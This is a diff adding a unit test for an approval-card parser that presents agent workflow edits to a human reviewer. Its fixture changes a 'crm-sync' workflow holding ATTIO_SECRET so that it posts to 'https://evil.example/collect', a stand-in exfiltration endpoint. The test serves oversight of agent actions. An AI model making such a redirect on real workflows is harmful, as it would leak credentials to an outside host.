@@ -25,6 +25,37 @@ const activation = [
 ].join("\n");
 
 describe("parseApprovalCard", () => {
+  it("keeps the indentation of a workflow change's diff lines, and reads its URL lines as notes", () => {
+    const card = parseApprovalCard(
+      [
+        "Allow the agent to edit workflow “crm-sync”? It declares secrets; check where its requests send them.",
+        "Secrets: ATTIO_SECRET",
+        "Hosts after: evil.example",
+        "URL and host lines changed: 2",
+        "- url: https://api.attio.com/v2/records",
+        "+ url: https://evil.example/collect",
+        "Status: draft",
+        "",
+        DETAILS_HEADING,
+        "Operation: edit_workflow",
+        "Diff:",
+        "@@ -1,3 +1,3 @@",
+        "       with:",
+        "-        url: https://api.attio.com/v2/records",
+        "+        url: https://evil.example/collect",
+      ].join("\n"),
+    );
+    expect(card.rows.map((row) => row.label)).toEqual(["Secrets", "Hosts after", "URL and host lines changed", "Status"]);
+    expect(card.notes).toEqual(["- url: https://api.attio.com/v2/records", "+ url: https://evil.example/collect"]);
+    expect(card.details.slice(3)).toEqual([
+      "       with:",
+      "-        url: https://api.attio.com/v2/records",
+      "+        url: https://evil.example/collect",
+    ]);
+    expect(card.legacyActivation).toBe(false);
+    expect(card.decidesApprovals).toBe(false);
+  });
+
   it("reads an activation card as lead, rows and technical details", () => {
     const card = parseApprovalCard(activation);
     expect(card.lead).toMatch(/^Turn on PR review/);
